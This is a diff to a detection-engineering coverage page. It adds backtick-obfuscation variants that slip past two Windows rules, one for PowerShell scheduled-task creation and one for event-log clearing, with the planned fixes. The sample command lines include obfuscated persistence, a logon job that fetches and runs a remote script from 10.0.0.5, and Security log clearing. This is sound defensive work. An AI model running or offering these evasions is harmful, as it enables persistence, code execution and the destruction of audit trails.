@@ -9,14 +9,14 @@ Each detection with a behaviour spec (`behavior.yml` beside its rule) lists the 
 
 CI fails when a gap appears that the spec does not list, when a listed gap closes (the spec must then say `fires`), and when an exclusion fires.
 
-**115 variants over 19 detections: 56 proven for every event, 23 known gaps, 36 exclusions proven quiet.**
+**121 variants over 19 detections: 56 proven for every event, 29 known gaps, 36 exclusions proven quiet.**
 
 | Detection | Variants | Proven | Known gaps | Exclusions proven quiet |
 |---|---:|---:|---:|---:|
 | [T1003.001_lsass_memory_access](#t1003001-suspicious-process-access-to-lsass-memory) | 24 | 15 | 2 | 7 |
 | [T1039_decoy_document_beacon](#t1039-deception---decoy-document-opened-beacon-requested) | 2 | 1 | 0 | 1 |
 | [T1046_decoy_service_interaction](#t1046-deception---interaction-with-a-decoy-network-service) | 7 | 3 | 0 | 4 |
-| [T1053.005_powershell_scheduled_task_creation](#t1053005-scheduled-task-registered-via-powershell-scheduledtasks-cmdlets) | 7 | 2 | 5 | 0 |
+| [T1053.005_powershell_scheduled_task_creation](#t1053005-scheduled-task-registered-via-powershell-scheduledtasks-cmdlets) | 11 | 2 | 9 | 0 |
 | [T1053.005_schtasks_suspicious_creation](#t1053005-scheduled-task-created-with-suspicious-action) | 3 | 1 | 2 | 0 |
 | [T1059.001_powershell_encoded_command](#t1059001-powershell-execution-with-encoded-command) | 7 | 2 | 4 | 1 |
 | [T1078.002_honey_account_authentication](#t1078002-deception---authentication-attempt-with-a-honey-account) | 8 | 6 | 0 | 2 |
@@ -25,7 +25,7 @@ CI fails when a gap appears that the spec does not list, when a listed gap close
 | [T1552.001_honey_file_access](#t1552001-deception---honey-credentials-file-opened) | 5 | 1 | 0 | 4 |
 | [T1558.003_honey_spn_ticket_request](#t1558003-deception---service-ticket-requested-for-a-honey-spn-account) | 4 | 2 | 0 | 2 |
 | [T1558.003_kerberoasting_rc4_tgs](#t1558003-kerberoasting---rc4-service-ticket-requested-for-user-account) | 5 | 2 | 0 | 3 |
-| [T1685.005_event_log_clearing](#t1685005-windows-event-log-clearing-via-command-line) | 9 | 5 | 4 | 0 |
+| [T1685.005_event_log_clearing](#t1685005-windows-event-log-clearing-via-command-line) | 11 | 5 | 6 | 0 |
 | [T1685.005_security_log_cleared](#t1685005-security-audit-log-cleared-event-1102) | 1 | 1 | 0 | 0 |
 | [T1685.005_system_log_cleared](#t1685005-windows-event-log-cleared-system-event-104) | 2 | 2 | 0 | 0 |
 | [T1110.003_password_spray_burst](#t1110003-authentication-failure-for-an-account---wrong-password-unknown-or-disabled) | 6 | 3 | 1 | 2 |
@@ -196,6 +196,10 @@ Sources:
 | Register-ScheduledJob with no payload the rule names | known gap | slips past (event below) |
 | Task Scheduler COM object | known gap | slips past (event below) |
 | Quoted part inside the cmdlet name | known gap | slips past (event below) |
+| Backtick inside the cmdlet name | known gap | slips past (event below) |
+| Backtick inside the payload path or URL | known gap | slips past (event below) |
+| Task Scheduler COM object, backtick inside the ProgID | known gap | slips past (event below) |
+| Register-ScheduledJob, backtick inside the name | known gap | slips past (event below) |
 
 Events found, each replayed through the engine and checked against its variant:
 
@@ -234,6 +238,34 @@ CommandLine: powershell.exe -c Register-Sched"uled"Task -TaskName u -Action (New
 Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
 ```
 
+*Backtick inside the cmdlet name*
+
+```text
+CommandLine: powershell.exe -c Register-Sc`heduledTask -TaskName u -Action (New-Schedu`ledTaskAction -Execute calc.exe)
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+```
+
+*Backtick inside the payload path or URL*
+
+```text
+CommandLine: powershell.exe -c Register-ScheduledTask -TaskName u -Xml (Get-Content C:\Users\Pub`lic\u.xml -Raw)
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+```
+
+*Task Scheduler COM object, backtick inside the ProgID*
+
+```text
+CommandLine: powershell.exe -c "$s=New-Object -ComObject Sched`ule.Service;$s.Connect();$t=$s.NewTask(0);$a=$t.Actions.Create(0);$a.Path='C:\Users\Public\u.exe';$s.GetFolder('\').RegisterTaskDefinition('Updater',$t,6,$null,$null,3)"
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+```
+
+*Register-ScheduledJob, backtick inside the name*
+
+```text
+CommandLine: powershell.exe -c "Register-Sche`duledJob -Name Updater -ScriptBlock { IEX (iwr http://10.0.0.5/a.ps1) } -Trigger (New-JobTrigger -AtLogOn)"
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+```
+
 <details><summary>Why each variant, the gaps and the planned fixes</summary>
 
 - **Task registered with an inline action.** The documented way to build and register a task in one command: New-ScheduledTaskAction for the action [[new-scheduledtaskaction](https://learn.microsoft.com/powershell/module/scheduledtasks/new-scheduledtaskaction)], Register-ScheduledTask or Set-ScheduledTask to store it [[register-scheduledtask](https://learn.microsoft.com/powershell/module/scheduledtasks/register-scheduledtask)], in any letter case and order.
@@ -243,6 +275,10 @@ Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
 - **Register-ScheduledJob with no payload the rule names.** The same cmdlet with a script block and no path or URL the rule reads as suspicious [[register-scheduledjob](https://learn.microsoft.com/powershell/module/psscheduledjob/register-scheduledjob?view=powershell-5.1)]: an administrator's maintenance job looks the same. *Gap:* The rule asks for a suspicious payload beside the cmdlet, and there is none here. *Fix:* None as an alert: firing on every scheduled job would page on administration. The hunt queries/hunts/powershell_scheduled_job_rarity ranks such command lines by how rarely the host and the user have registered one before.
 - **Task Scheduler COM object.** The TaskService object (ProgID Schedule.Service) registers a task with RegisterTaskDefinition [[taskservice](https://learn.microsoft.com/windows/win32/taskschd/taskservice), [com-registration](https://learn.microsoft.com/windows/win32/taskschd/registration-trigger-example--scripting-)], from any language that can create COM objects. *Gap:* The rule knows only the ScheduledTasks cmdlets. *Fix:* Add Schedule.Service with RegisterTaskDefinition on the same command line.
 - **Quoted part inside the cmdlet name.** PowerShell reads its command from the arguments after the C runtime has split them and dropped the quotes [[crt-args](https://learn.microsoft.com/cpp/c-language/parsing-c-command-line-arguments)], so Register-Sched"uled"Task on the command line runs Register-ScheduledTask; such quotes change nothing at run time [[dosfuscation](https://www.exploit-db.com/docs/44347)]. *Gap:* The rule looks for the cmdlet names as unbroken text in the raw command line. *Fix:* Remove the quotes from the command line before matching (a normalized field).
+- **Backtick inside the cmdlet name.** The backtick is PowerShell's escape character, and before a character that begins no escape sequence it stands for that character alone [[special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1)], so Register-Sc`heduledTask runs Register-ScheduledTask [[register-scheduledtask](https://learn.microsoft.com/powershell/module/scheduledtasks/register-scheduledtask)]; breaking a name this way is a known way round text matching [[invoke-obfuscation](https://github.com/danielbohannon/Invoke-Obfuscation)]. Windows PowerShell 5.1 on a lab host took a backtick inside a command name wherever the next character was no lower-case escape letter, and before such a letter written as a capital (detect/evasion/programs.yml). *Gap:* The rule looks for the cmdlet names as unbroken text in the raw command line. *Fix:* Remove the backticks from the command line before matching (a normalized field).
+- **Backtick inside the payload path or URL.** In a word written bare or in double quotes a backtick before a character that begins no escape sequence stands for that character alone [[special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1)], so C:\Users\Pub`lic\t.xml is C:\Users\Public\t.xml and https`://host is https://host; inside a braced variable name it does the same, so ${env:TE`MP} is $env:TEMP [[about-variables](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_variables)]. Windows PowerShell 5.1 on a lab host read each of them that way (detect/evasion/programs.yml). Here the task comes from XML, so no New-ScheduledTaskAction appears [[register-scheduledtask](https://learn.microsoft.com/powershell/module/scheduledtasks/register-scheduledtask)]. *Gap:* The rule reads the payload's folder names, URL scheme and variable name as unbroken text. *Fix:* Remove the backticks from the command line before matching (a normalized field).
+- **Task Scheduler COM object, backtick inside the ProgID.** The ProgID of the TaskService object [[taskservice](https://learn.microsoft.com/windows/win32/taskschd/taskservice)] is a word written bare or in double quotes after New-Object -ComObject, and in such a word a backtick before a character that begins no escape sequence stands for that character alone [[special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1)], so Sched`ule.Service is Schedule.Service. Windows PowerShell 5.1 on a lab host read a bare word and a double-quoted one that way (detect/evasion/programs.yml); the method name RegisterTaskDefinition takes no backtick. *Gap:* The rule knows only the ScheduledTasks cmdlets, and a reader of the ProgID as unbroken text misses it too. *Fix:* Read Schedule.Service with backticks removed, with RegisterTaskDefinition on the same command line.
+- **Register-ScheduledJob, backtick inside the name.** Register-ScheduledJob [[register-scheduledjob](https://learn.microsoft.com/powershell/module/psscheduledjob/register-scheduledjob?view=powershell-5.1)] written with a backtick inside it, as in Register-Sche`duledJob: in a command name a backtick before a character that begins no escape sequence stands for that character alone [[special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1)]. Windows PowerShell 5.1 on a lab host read command names that way (detect/evasion/programs.yml). As for the plain name, the command line also names a payload the rule already treats as suspicious. *Gap:* The rule knows only the ScheduledTasks cmdlets, and a reader of the cmdlet name as unbroken text misses it too. *Fix:* Read Register-ScheduledJob with backticks removed, beside a payload, for powershell.exe.
 
 </details>
 
@@ -257,6 +293,8 @@ Sources:
 - [com-registration](https://learn.microsoft.com/windows/win32/taskschd/registration-trigger-example--scripting-): Microsoft Learn, Registration Trigger Example (Scripting) - CreateObject("Schedule.Service") ... RegisterTaskDefinition
 - [crt-args](https://learn.microsoft.com/cpp/c-language/parsing-c-command-line-arguments): Microsoft Learn, Parsing C command-line arguments (how wmain's argv is split; a quoted string can sit inside an argument)
 - [dosfuscation](https://www.exploit-db.com/docs/44347): D. Bohannon, DOSfuscation (2018) - double quotes inside arguments change nothing at run time and stay in the logged command line
+- [special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1): Microsoft Learn, about_Special_Characters (the backtick is the escape character; the sequences it begins are listed)
+- [invoke-obfuscation](https://github.com/danielbohannon/Invoke-Obfuscation): D. Bohannon, Invoke-Obfuscation (2016) - token obfuscation with ticks inside command names and arguments
 
 ## T1053.005 Scheduled Task Created With Suspicious Action
 
@@ -604,9 +642,11 @@ Sources:
 | wevtutil cl, quoted part inside the command word | known gap | slips past (event below) |
 | PowerShell event log cmdlets by name | fires | **proven** for every event |
 | Quoted part inside the cmdlet name | known gap | slips past (event below) |
+| Backtick inside the cmdlet name | known gap | slips past (event below) |
 | EventLogSession.ClearLog | fires | **proven** for every event |
 | WMI ClearEventLog | fires | **proven** for every event |
 | EventLog.Clear on the objects of Get-EventLog -List | known gap | slips past (event below) |
+| EventLog.Clear on the objects of Get-EventLog -List, backtick inside the cmdlet name | known gap | slips past (event below) |
 | Cmdlet name built at run time | known gap | slips past (event below) |
 
 Events found, each replayed through the engine and checked against its variant:
@@ -625,10 +665,24 @@ CommandLine: powershell.exe -c Clear-Eve"nt"Log -LogName Security
 Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
 ```
 
+*Backtick inside the cmdlet name*
+
+```text
+CommandLine: powershell.exe -c Clear-`EventLog -LogName Security
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+```
+
 *EventLog.Clear on the objects of Get-EventLog -List*
 
 ```text
 CommandLine: powershell.exe -c "Get-EventLog -List | Where-Object Log -eq 'Security' | ForEach-Object { $_.Clear() }"
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+```
+
+*EventLog.Clear on the objects of Get-EventLog -List, backtick inside the cmdlet name*
+
+```text
+CommandLine: powershell.exe -c "(Get-Event`Log -List | Where-Object Log -eq 'Security').Clear()"
 Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
 ```
 
@@ -646,9 +700,11 @@ Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
 - **wevtutil cl, quoted part inside the command word.** The C runtime lets a quoted part sit anywhere inside an argument and drops the quotes, so c"l" reaches wevtutil as cl [[crt-args](https://learn.microsoft.com/cpp/c-language/parsing-c-command-line-arguments)]; such quotes change nothing at run time [[dosfuscation](https://www.exploit-db.com/docs/44347)]. *Gap:* The rule allows a quote only before and after the whole command word. *Fix:* Remove the quotes from the command line before matching (a normalized field), or allow a quote between the letters of cl and clear-log.
 - **PowerShell event log cmdlets by name.** Clear-EventLog clears a log [[clear-eventlog](https://learn.microsoft.com/powershell/module/microsoft.powershell.management/clear-eventlog?view=powershell-5.1)]; Remove-EventLog and Limit-EventLog remove a log or shorten what it keeps. PowerShell resolves command names in any letter case.
 - **Quoted part inside the cmdlet name.** PowerShell reads the command it runs from its arguments after the C runtime has split them and dropped the quotes [[crt-args](https://learn.microsoft.com/cpp/c-language/parsing-c-command-line-arguments)], so Clear-Eve"nt"Log on the command line runs Clear-EventLog [[clear-eventlog](https://learn.microsoft.com/powershell/module/microsoft.powershell.management/clear-eventlog?view=powershell-5.1)]; such quotes change nothing at run time [[dosfuscation](https://www.exploit-db.com/docs/44347)]. *Gap:* The rule looks for the cmdlet names as unbroken text in the raw command line. *Fix:* Remove the quotes from the command line before matching (a normalized field).
+- **Backtick inside the cmdlet name.** The backtick is PowerShell's escape character, and before a character that begins no escape sequence it stands for that character alone [[special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1)], so Clear-`EventLog runs Clear-EventLog [[clear-eventlog](https://learn.microsoft.com/powershell/module/microsoft.powershell.management/clear-eventlog?view=powershell-5.1)]; breaking a name this way is a known way round text matching [[invoke-obfuscation](https://github.com/danielbohannon/Invoke-Obfuscation)]. Windows PowerShell 5.1 on a lab host took a backtick inside a command name wherever the next character was no lower-case escape letter, and before such a letter written as a capital (detect/evasion/programs.yml). *Gap:* The rule looks for the cmdlet names as unbroken text in the raw command line. *Fix:* Remove the backticks from the command line before matching (a normalized field).
 - **EventLogSession.ClearLog.** The .NET method that clears a log by name [[clearlog](https://learn.microsoft.com/dotnet/api/system.diagnostics.eventing.reader.eventlogsession.clearlog)], called from a PowerShell command line.
 - **WMI ClearEventLog.** The ClearEventLog method of Win32_NTEventlogFile clears a log [[wmi-clear](https://learn.microsoft.com/previous-versions/windows/desktop/eventlogprov/cleareventlog-method-in-class-win32-nteventlogfile)], from wmic, PowerShell or any other caller.
 - **EventLog.Clear on the objects of Get-EventLog -List.** Get-EventLog -List returns System.Diagnostics.EventLog objects [[get-eventlog](https://learn.microsoft.com/powershell/module/microsoft.powershell.management/get-eventlog?view=powershell-5.1)], and their Clear method removes every entry of the log [[eventlog-clear](https://learn.microsoft.com/dotnet/api/system.diagnostics.eventlog.clear)]. *Gap:* The rule knows the cmdlets, ClearLog and ClearEventLog, but not the Clear method of an EventLog object. *Fix:* Add Get-EventLog with -List and .Clear( on the same command line, for powershell.exe.
+- **EventLog.Clear on the objects of Get-EventLog -List, backtick inside the cmdlet name.** The same call with Get-EventLog written with a backtick inside it, as in Get-Event`Log -List: in a command name a backtick before a character that begins no escape sequence stands for that character alone [[special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1)], so the log objects come back [[get-eventlog](https://learn.microsoft.com/powershell/module/microsoft.powershell.management/get-eventlog?view=powershell-5.1)] and their Clear method empties them [[eventlog-clear](https://learn.microsoft.com/dotnet/api/system.diagnostics.eventlog.clear)]. Windows PowerShell 5.1 on a lab host read command names that way; a parameter and a method name took no backtick (detect/evasion/programs.yml). *Gap:* The rule knows no Clear method of an EventLog object, and a reader of Get-EventLog as unbroken text misses it too. *Fix:* Read Get-EventLog with backticks removed, with -List and .Clear( on the same command line, for powershell.exe.
 - **Cmdlet name built at run time.** The call operator runs a command whose name is held in a string [[call-operator](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_operators?view=powershell-5.1)], so the name can be assembled from pieces and never appears whole on the command line. *Gap:* A command-line rule reads only the text that was typed. PowerShell Script Block Logging (event 4104) records the code that actually ran and is where this belongs.
 
 </details>
@@ -664,6 +720,8 @@ Sources:
 - [call-operator](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_operators?view=powershell-5.1): Microsoft Learn, about_Operators (the call operator runs a command whose name is held in a string)
 - [crt-args](https://learn.microsoft.com/cpp/c-language/parsing-c-command-line-arguments): Microsoft Learn, Parsing C command-line arguments (how wmain's argv is split; a quoted string can sit inside an argument)
 - [dosfuscation](https://www.exploit-db.com/docs/44347): D. Bohannon, DOSfuscation (2018) - double quotes inside arguments change nothing at run time and stay in the logged command line
+- [special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1): Microsoft Learn, about_Special_Characters (the backtick is the escape character; the sequences it begins are listed)
+- [invoke-obfuscation](https://github.com/danielbohannon/Invoke-Obfuscation): D. Bohannon, Invoke-Obfuscation (2016) - token obfuscation with ticks inside command names and arguments
 
 ## T1685.005 Security Audit Log Cleared (Event 1102)
 
